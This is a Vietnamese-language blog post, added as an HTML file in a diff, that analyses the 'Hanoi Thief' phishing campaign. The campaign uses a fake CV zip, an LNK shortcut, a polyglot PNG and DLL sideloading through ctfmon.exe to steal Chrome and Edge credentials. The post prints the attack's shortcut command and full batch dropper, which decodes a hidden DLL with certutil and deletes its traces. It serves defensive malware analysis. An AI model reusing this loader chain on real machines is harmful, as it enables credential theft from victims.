@@ -1,0 +1,262 @@
+<!DOCTYPE html>
+<html lang="vi" data-theme="light">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Phân tích mã độc Hanoi Thief | revnerd</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Be+Vietnam+Pro:wght@400;500;700&family=JetBrains+Mono:wght@400;700;800&display=swap" rel="stylesheet">
+  <style>
+    :root {
+      --bg: #f5f7fb;
+      --panel: #ffffff;
+      --ink: #17203a;
+      --muted: #5a6480;
+      --line: #d5dbea;
+      --accent: #2b45c4;
+      --mark: #ffe14d;
+      --mark-ink: #17203a;
+      --cve: #c2362b;
+      --mal: #7b3fc4;
+      --ctf: #0b7a6b;
+      --rant: #a85f00;
+      --mono: "JetBrains Mono", ui-monospace, Consolas, monospace;
+      --sans: "Be Vietnam Pro", system-ui, sans-serif;
+    }
+    :root[data-theme="dark"] {
+      --bg: #141a2e;
+      --panel: #1b2340;
+      --ink: #e6e9f5;
+      --muted: #9aa4c4;
+      --line: #313b61;
+      --accent: #93a7ff;
+      --cve: #ff8278;
+      --mal: #c79bff;
+      --ctf: #52d3bd;
+      --rant: #ffb454;
+    }
+
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      background: var(--bg);
+      color: var(--ink);
+      font: 16px/1.65 var(--sans);
+    }
+    ::selection { background: var(--mark); color: var(--mark-ink); }
+    a { color: var(--accent); text-underline-offset: 3px; }
+    a:focus-visible, button:focus-visible { outline: 2px solid var(--accent); outline-offset: 3px; }
+
+    .wrap { max-width: 880px; margin: 0 auto; padding: 0 20px; }
+
+    .top {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      gap: 16px;
+      padding-top: 20px;
+      padding-bottom: 20px;
+    }
+    .brand { font: 700 1rem var(--mono); color: var(--ink); text-decoration: none; }
+    nav { display: flex; align-items: center; gap: 18px; font-size: .92rem; }
+    nav a { color: var(--muted); text-decoration: none; }
+    nav a:hover { color: var(--ink); }
+    .theme {
+      font: inherit;
+      color: var(--ink);
+      background: var(--panel);
+      border: 1px solid var(--line);
+      border-radius: 6px;
+      padding: 3px 12px;
+      cursor: pointer;
+    }
+
+    article.wu { padding-top: 24px; padding-bottom: 56px; max-width: 800px; }
+    h1 { font: 800 clamp(2rem, 7vw, 3.2rem)/1.15 var(--mono); letter-spacing: -.04em; }
+    .meta { margin: 12px 0 32px; color: var(--muted); font-size: .95rem; }
+    .meta b { color: var(--mal); font: 700 .9rem var(--mono); margin-right: 10px; }
+    h2 { font-size: 1.35rem; margin: 40px 0 14px; }
+    h3 { font-size: 1.08rem; margin: 24px 0 10px; }
+    p, ol, ul { margin-bottom: 16px; }
+    ol, ul { padding-left: 24px; }
+    li { margin-bottom: 8px; }
+    code { font: .88em var(--mono); background: var(--panel); border: 1px solid var(--line); border-radius: 4px; padding: 1px 5px; overflow-wrap: anywhere; }
+    .shot { display: block; width: fit-content; max-width: 100%; margin: 0 auto 18px; background: #fff; border: 1px solid var(--line); border-radius: 8px; padding: 8px; }
+    .shot img { display: block; max-width: 100%; height: auto; }
+    .shots2 { display: flex; flex-wrap: wrap; gap: 14px; justify-content: center; margin-bottom: 18px; }
+    .shots2 .shot { margin-bottom: 0; }
+    .code { margin-bottom: 20px; background: var(--panel); border: 1px solid var(--line); border-radius: 8px; }
+    .bar { display: flex; justify-content: space-between; padding: 6px 14px; border-bottom: 1px solid var(--line); font: .82rem var(--mono); color: var(--muted); }
+    .copy { font: inherit; color: var(--accent); background: none; border: 0; cursor: pointer; }
+    pre { overflow-x: auto; padding: 14px; }
+    pre code { background: none; border: 0; padding: 0; font-size: .82rem; line-height: 1.7; overflow-wrap: normal; }
+    table.cmdtab { width: 100%; border-collapse: collapse; margin-bottom: 20px; font-size: .88rem; }
+    table.cmdtab th, table.cmdtab td { border: 1px solid var(--line); padding: 8px 12px; text-align: left; vertical-align: top; }
+    table.cmdtab th { background: var(--panel); font: 700 .82rem var(--mono); color: var(--mal); }
+    table.cmdtab td:first-child { font: .82rem var(--mono); white-space: normal; overflow-wrap: anywhere; }
+    footer.wrap { max-width: 800px; border-top: 1px solid var(--line); padding-top: 22px; padding-bottom: 36px; font-size: .9rem; color: var(--muted); }
+  </style>
+</head>
+<body>
+  <div class="wrap top">
+    <a class="brand" href="../">revnerd</a>
+    <nav>
+      <a href="../#posts">Bài viết</a>
+      <a href="../#about">Giới thiệu</a>
+      <button class="theme" type="button" id="theme">Nền tối</button>
+    </nav>
+  </div>
+  <main>
+  <article class="wrap wu">
+    <h1>Phân tích mã độc Hanoi Thief</h1>
+    <p class="meta"><b>Malware Analysis</b> Chiến dịch phishing giả CV nhắm vào nhà tuyển dụng, đánh cắp dữ liệu trình duyệt qua DLL sideloading. Tác giả: revnerd.</p>
+
+<h2>I. Thông tin</h2>
+<p>Nhóm APT của SEQRITE Labs đã theo dõi các mối đe dọa trên toàn cầu và gần đây phát hiện một chiến dịch nhắm vào các phòng CNTT và nhà tuyển dụng nhân sự tại Việt Nam, sử dụng các payload giả mạo dưới dạng sơ yếu lý lịch (CV). Các nhà nghiên cứu khác cũng đã ghi nhận hoạt động tương tự.</p>
+<p>Vào ngày 3/11/2025, một tệp <code>.zip</code> dùng để phishing là <code>Le-Xuan-Son_CV.zip</code> được phát hiện, tệp này được nén lại để che giấu tải trọng bên trong. Tệp có các file sau:</p>
+<a class="shot" href="hanoi-thief/zip-contents.png"><img src="hanoi-thief/zip-contents.png" alt="Nội dung file nén Le-Xuan-Son_CV.zip gồm CV.pdf.lnk và offsec-certified-professional.png" loading="lazy"></a>
+<p>Tệp đầu tiên là tệp LNK có tên <code>CV.pdf.lnk</code>, tệp thứ hai là payload giả có tên <code>offsec-certified-professional.png</code>, đóng vai trò là mồi nhử và cũng là nơi chứa payload tập lệnh <code>.bat</code> (batch).</p>
+<a class="shot" href="hanoi-thief/attack-flow.png"><img src="hanoi-thief/attack-flow.png" alt="Sơ đồ luồng tấn công của chiến dịch Hanoi Thief" loading="lazy"></a>
+
+<h2>II. Phân tích</h2>
+<a class="shot" href="hanoi-thief/lnk-intro.png"><img src="hanoi-thief/lnk-intro.png" alt="Giới thiệu về cấu trúc tệp shortcut .lnk" loading="lazy"></a>
+<p>Tệp <code>.lnk</code> còn gọi là tệp shortcut, thường được dùng trong Windows làm tệp đại diện cho một ứng dụng nào đó. Các shortcut có thể được tạo ở nhiều vị trí (thường thấy nhất là ở màn hình Desktop, Taskbar và Start Menu) phục vụ hoạt động người dùng.</p>
+<div class="shots2">
+  <a class="shot" href="hanoi-thief/shortcut-example-1.png"><img src="hanoi-thief/shortcut-example-1.png" alt="Ví dụ properties của shortcut Chrome hợp lệ, phần 1" loading="lazy"></a>
+  <a class="shot" href="hanoi-thief/shortcut-example-2.png"><img src="hanoi-thief/shortcut-example-2.png" alt="Ví dụ properties của shortcut Chrome hợp lệ, phần 2" loading="lazy"></a>
+</div>
+<p>Khi nhấn vào một file <code>.lnk</code>, file sẽ chuyển hướng đến ứng dụng chính (thường nằm trong thư mục Program Files) và thực thi chương trình bình thường. Hình trên minh họa một shortcut của Chrome với target khi thực thi là app chính trong Program Files.</p>
+<p>Khi mở tệp <code>Le_Xuan_Son-CV.zip</code> trong hệ điều hành Windows, tệp <code>CV.pdf.lnk</code> chỉ hiển thị dạng <code>CV.pdf</code>, khiến nạn nhân mất cảnh giác và nhấn vào.</p>
+<a class="shot" href="hanoi-thief/fake-cv-icon.png"><img src="hanoi-thief/fake-cv-icon.png" alt="Shortcut CV.pdf.lnk hiển thị icon và tên như một file CV.pdf bình thường" loading="lazy"></a>
+
+<p>Kiểm tra Properties file CV, ta thấy target của file shortcut này gọi cmd, sau đó thực thi <code>ftp.exe</code> để thực thi file ảnh gửi kèm với CV.</p>
+<a class="shot" href="hanoi-thief/lnk-properties.png"><img src="hanoi-thief/lnk-properties.png" alt="Properties của shortcut cho thấy target gọi cmd.exe và ftp.exe" loading="lazy"></a>
+<div class="code"><div class="bar"><span>Target</span><button type="button" class="copy">Sao chép</button></div><pre><code>C:\Windows\system32\cmd.exe /c ftp.exe -s:"offsec-certified-professional.png"</code></pre></div>
+<p>Đoạn mã thực thi lệnh bằng cmd, tham số <code>/c</code> thực thi đoạn mã nằm trong một string (<code>-s</code>) và tắt cửa sổ cmd sau khi thực thi xong.</p>
+<a class="shot" href="hanoi-thief/cmd-breakdown.png"><img src="hanoi-thief/cmd-breakdown.png" alt="Phân tích chi tiết tham số dòng lệnh của shortcut độc hại" loading="lazy"></a>
+
+<p>Vậy khi click vào thì <code>cmd.exe</code> sẽ mở file ảnh này và thực thi đoạn mã. Kiểm tra file ảnh bằng trình xem ảnh thông thường không trả về kết quả gì, kiểm tra loại file bằng DIE (Detect It Easy).</p>
+<p>File ảnh này thực chất là một file đa tầng (polyglot) nhưng được đổi extension thành <code>.png</code> để giả mạo file hợp lệ, nhưng thực chất đây là file text chứa lệnh.</p>
+<a class="shot" href="hanoi-thief/die-check.png"><img src="hanoi-thief/die-check.png" alt="Kiểm tra file offsec-certified-professional.png bằng công cụ DIE" loading="lazy"></a>
+<p>Thực hiện đổi cách đọc file từ ảnh sang text bằng cách mở trong Notepad:</p>
+<a class="shot" href="hanoi-thief/notepad-open.png"><img src="hanoi-thief/notepad-open.png" alt="Mở file polyglot bằng Notepad để xem dạng text" loading="lazy"></a>
+<p>Sẽ mở được toàn bộ file:</p>
+<a class="shot" href="hanoi-thief/payload-content.png"><img src="hanoi-thief/payload-content.png" alt="Toàn bộ nội dung payload bên trong file ảnh giả mạo" loading="lazy"></a>
+<p>Phần đầu của file là một chuỗi lệnh bat:</p>
+<a class="shot" href="hanoi-thief/bat-commands.png"><img src="hanoi-thief/bat-commands.png" alt="Chuỗi lệnh batch nhúng trong file polyglot" loading="lazy"></a>
+
+<div class="code"><div class="bar"><span>Batch</span><button type="button" class="copy">Sao chép</button></div><pre><code>!DeviceCredentialDeployment.exe
+!cmd.exe /c for /r C:\Windows\System32\ %i in (*ertu*.exe) do copy %i C:\ProgramData\lala.exe /y
+!cmd.exe /c copy "offsec-certified-professional.png" "C:\ProgramData\CV-Nguyen-Van-A.pdf"
+!explorer.exe C:\ProgramData\CV-Nguyen-Van-A.pdf
+!findstr /R "TVqQAAMAAAAEAAAA//8AAL" "offsec-certified-professional.png" > "C:\ProgramData\b64.tmp"
+&&
+findstr /V /C:"findstr /R" "C:\ProgramData\b64.tmp" > "%temp%\b64.tmp"
+&&
+move /Y "%temp%\b64.tmp" "C:\ProgramData\b64.tmp" >null
+!certutil -decode C:\ProgramData\b64.tmp C:\ProgramData\MsCtfMonitor.dll
+!cmd.exe /c copy "C:\Windows\System32\ctfmon.exe" "C:\ProgramData\ctfmon.exe"
+!start C:\ProgramData\ctfmon.exe
+!cmd.exe /c del C:\ProgramData\lala.exe
+!cmd.exe /c del C:\ProgramData\b64.tmp
+quit</code></pre></div>
+
+<p><em>Phân tích lệnh:</em></p>
+<table class="cmdtab">
+  <tr><th>Lệnh</th><th>Ý nghĩa</th></tr>
+  <tr><td>DeviceCredentialDeployment.exe</td><td>Thực thi chạy ẩn cmd dưới nền.</td></tr>
+  <tr><td>cmd.exe /c for /r C:\Windows\System32\ %i in (*ertu*.exe) do copy %i C:\ProgramData\lala.exe /y</td><td>Tìm kiếm toàn bộ thư mục System32 để tìm certutil.exe, sao chép sang ProgramData và đổi tên thành lala.exe.</td></tr>
+  <tr><td>cmd.exe /c copy "offsec-certified-professional.png" "C:\ProgramData\CV-Nguyen-Van-A.pdf"</td><td>Sao chép offsec-certified-professional.png sang ProgramData và đổi thành CV-Nguyen-Van-A.pdf.</td></tr>
+  <tr><td>explorer.exe C:\ProgramData\CV-Nguyen-Van-A.pdf</td><td>Mở CV-Nguyen-Van-A.pdf vừa sao chép ra màn hình, lừa nạn nhân.</td></tr>
+  <tr><td>findstr /R "TVqQAAMAAAAEAAAA//8AAL" "offsec-certified-professional.png" > "C:\ProgramData\b64.tmp"</td><td>Tìm kiếm một chuỗi trong file ảnh payload và chuyển vào b64.tmp trong ProgramData.</td></tr>
+  <tr><td>findstr /V /C:"findstr /R" "C:\ProgramData\b64.tmp" > "%temp%\b64.tmp"</td><td>Loại bỏ dòng chứa "findstr /R" trong file b64.tmp và ghi file này vào thư mục %temp%.</td></tr>
+  <tr><td>move /Y "%temp%\b64.tmp" "C:\ProgramData\b64.tmp" >null</td><td>Ghi đè file b64.tmp trong ProgramData bằng file trong %temp%.</td></tr>
+  <tr><td>certutil -decode C:\ProgramData\b64.tmp C:\ProgramData\MsCtfMonitor.dll</td><td>Dùng certutil để giải mã b64.tmp, biến payload này thành một DLL là MsCtfMonitor.dll.</td></tr>
+  <tr><td>cmd.exe /c copy "C:\Windows\System32\ctfmon.exe" "C:\ProgramData\ctfmon.exe"</td><td>Sao chép file ctfmon.exe trong System32 sang ProgramData.</td></tr>
+  <tr><td>start C:\ProgramData\ctfmon.exe</td><td>Thực thi ctfmon.exe.</td></tr>
+  <tr><td>cmd.exe /c del C:\ProgramData\lala.exe</td><td>Xóa dấu vết file lala.exe.</td></tr>
+  <tr><td>cmd.exe /c del C:\ProgramData\b64.tmp</td><td>Xóa dấu vết file b64.tmp.</td></tr>
+</table>
+
+<p>Đoạn mã thực hiện tìm kiếm payload trong file ảnh payload giả mạo:</p>
+<a class="shot" href="hanoi-thief/findstr-extract.png"><img src="hanoi-thief/findstr-extract.png" alt="Lệnh findstr trích xuất chuỗi base64 từ file ảnh giả mạo" loading="lazy"></a>
+<p>Sau đó chuyển đoạn payload này ra một file tạm <code>b64.tmp</code>, giải mã bằng <code>certutil</code> và đổi tên thành <code>MsCtfMonitor.dll</code>, kiểm tra DLL này bằng DIE:</p>
+<a class="shot" href="hanoi-thief/die-dll-check.png"><img src="hanoi-thief/die-dll-check.png" alt="Kiểm tra file MsCtfMonitor.dll vừa giải mã bằng DIE" loading="lazy"></a>
+
+<h3>DLL sideloading qua ctfmon.exe</h3>
+<p>Thực hiện phân tích DLL này bằng IDA:</p>
+<a class="shot" href="hanoi-thief/ida-exports.png"><img src="hanoi-thief/ida-exports.png" alt="Danh sách hàm export của MsCtfMonitor.dll trong IDA" loading="lazy"></a>
+<p>DLL này export ra một hàm là <code>DoMsCtfMonitor</code>, kiểm tra hàm này:</p>
+<a class="shot" href="hanoi-thief/domsctfmonitor.png"><img src="hanoi-thief/domsctfmonitor.png" alt="Nội dung hàm export DoMsCtfMonitor" loading="lazy"></a>
+<p>Hàm này thực hiện nhảy đến một hàm con khác, tiếp tục nhảy đến hàm này:</p>
+<a class="shot" href="hanoi-thief/jump-subfunction.png"><img src="hanoi-thief/jump-subfunction.png" alt="Chuỗi nhảy hàm (jump chain) dẫn tới hàm thực thi chính" loading="lazy"></a>
+
+<p><strong>Quy trình hoạt động:</strong></p>
+<ol>
+  <li>
+    Hàm <code>sub_180011393</code> lấy threadID.
+    <a class="shot" href="hanoi-thief/get-threadid.png"><img src="hanoi-thief/get-threadid.png" alt="Hàm sub_180011393 lấy threadID" loading="lazy"></a>
+    <a class="shot" href="hanoi-thief/create-event.png"><img src="hanoi-thief/create-event.png" alt="Khởi tạo và đánh dấu event trong tiến trình" loading="lazy"></a>
+  </li>
+  <li>Tạo một event và đánh dấu event này đã được sở hữu.</li>
+  <li>
+    Trong event thực hiện 2 hành vi độc hại, tạo một chuỗi và cấp phát vùng nhớ cho chuỗi này:
+    <ul>
+      <li>Hàm <code>sub_1800111EF</code> thực hiện hành vi lấy cắp dữ liệu: tên máy tính, tên người dùng, lịch sử truy cập web trên Chrome, thông tin đăng nhập trên Chrome, lịch sử truy cập web trên Edge, thông tin đăng nhập trên Edge.
+        <a class="shot" href="hanoi-thief/steal-data-1.png"><img src="hanoi-thief/steal-data-1.png" alt="Hàm sub_1800111EF thu thập dữ liệu trình duyệt, phần 1" loading="lazy"></a>
+        <a class="shot" href="hanoi-thief/steal-data-2.png"><img src="hanoi-thief/steal-data-2.png" alt="Hàm sub_1800111EF thu thập dữ liệu trình duyệt, phần 2" loading="lazy"></a>
+        <a class="shot" href="hanoi-thief/steal-data-3.png"><img src="hanoi-thief/steal-data-3.png" alt="Hàm sub_1800111EF thu thập dữ liệu trình duyệt, phần 3" loading="lazy"></a>
+      </li>
+      <li>Hàm <code>sub_180011023</code> thực hiện kết nối Internet và kết nối đến C2 server, gửi thông tin lấy được tới server này.
+        <a class="shot" href="hanoi-thief/c2-connect.png"><img src="hanoi-thief/c2-connect.png" alt="Hàm sub_180011023 thiết lập kết nối tới C2 server" loading="lazy"></a>
+      </li>
+    </ul>
+  </li>
+  <li>Sau đó mã độc giải phóng vùng nhớ và kết thúc chương trình.</li>
+</ol>
+
+<p>Khi thực hiện lấy dữ liệu, mã độc thực hiện truy vấn SQL trong lịch sử browser để lấy dữ liệu:</p>
+<a class="shot" href="hanoi-thief/sql-query.png"><img src="hanoi-thief/sql-query.png" alt="Truy vấn SQL trên database lịch sử trình duyệt" loading="lazy"></a>
+<p>Sau khi cấp phát vùng nhớ cho chuỗi dữ liệu, gọi đến hàm <code>sub_1800110B4</code> và thực hiện truy vấn dữ liệu đăng nhập:</p>
+<a class="shot" href="hanoi-thief/login-data-query.png"><img src="hanoi-thief/login-data-query.png" alt="Hàm sub_1800110B4 truy vấn dữ liệu đăng nhập đã lưu" loading="lazy"></a>
+<p>Mã độc có hành vi tìm cách giải mã mật khẩu, sau khi lấy ra mật khẩu người dùng, gọi hàm <code>sub_180011069</code> để thực hiện giải mã:</p>
+<a class="shot" href="hanoi-thief/decrypt-password-1.png"><img src="hanoi-thief/decrypt-password-1.png" alt="Hàm sub_180011069 giải mã mật khẩu đã thu thập, phần 1" loading="lazy"></a>
+<a class="shot" href="hanoi-thief/decrypt-password-2.png"><img src="hanoi-thief/decrypt-password-2.png" alt="Hàm sub_180011069 giải mã mật khẩu đã thu thập, phần 2" loading="lazy"></a>
+<p>Tương tự, mã độc lấy dữ liệu truy cập website của người dùng:</p>
+<a class="shot" href="hanoi-thief/website-history.png"><img src="hanoi-thief/website-history.png" alt="Mã độc truy xuất lịch sử truy cập website của nạn nhân" loading="lazy"></a>
+
+<h2>III. Kết luận</h2>
+<p>Mã độc này hoạt động dựa vào 3 phase:</p>
+<ol>
+  <li>Nạn nhân bị gửi file zip <code>le_xuan_son-CV.zip</code>, giải nén ra được một file shortcut <code>CV.pdf</code> và một file payload giả mạo dạng ảnh PNG <code>offsec-certified-professional.png</code>, rồi nhấn vào file shortcut. File này mở cmd hoạt động ngầm, tìm kiếm payload bị mã hóa base64 và đưa payload đã giải mã vào một file khác trong thư mục ẩn ProgramData, khôi phục payload này thành một DLL <code>MsCtfMonitor.dll</code> trong khi vẫn mở <code>CV-Nguyen-Van-A.pdf</code> để lừa người dùng.</li>
+  <li>Mã độc sao chép <code>ctfmon.exe</code> vào thư mục ẩn ProgramData, sau đó thực thi tệp này và lợi dụng thứ tự tải DLL để thực thi <code>MsCtfMonitor.dll</code> (DLL Sideloading).</li>
+  <li>DLL này thực hiện lấy dữ liệu duyệt web của người dùng trên Chrome và Edge, sau đó gửi dữ liệu này về một C2 server.</li>
+</ol>
+
+  </article>
+  </main>
+  <footer class="wrap">© 2026 revnerd. <a href="../">Về trang chủ</a>.</footer>
+  <script>
+    const btn = document.getElementById("theme");
+    function setTheme(t) {
+      document.documentElement.dataset.theme = t;
+      btn.textContent = t === "dark" ? "Nền sáng" : "Nền tối";
+    }
+    let saved = null;
+    try { saved = localStorage.getItem("theme"); } catch (e) {}
+    setTheme(saved || "light");
+    btn.addEventListener("click", () => {
+      const next = document.documentElement.dataset.theme === "dark" ? "light" : "dark";
+      setTheme(next);
+      try { localStorage.setItem("theme", next); } catch (e) {}
+    });
+    document.querySelectorAll(".copy").forEach((b) => b.addEventListener("click", async () => {
+      try {
+        await navigator.clipboard.writeText(b.closest(".code").querySelector("code").textContent);
+        b.textContent = "Đã chép";
+      } catch (e) { b.textContent = "Không chép được"; }
+      setTimeout(() => (b.textContent = "Sao chép"), 1500);
+    }));
+  </script>
+</body>
+</html>
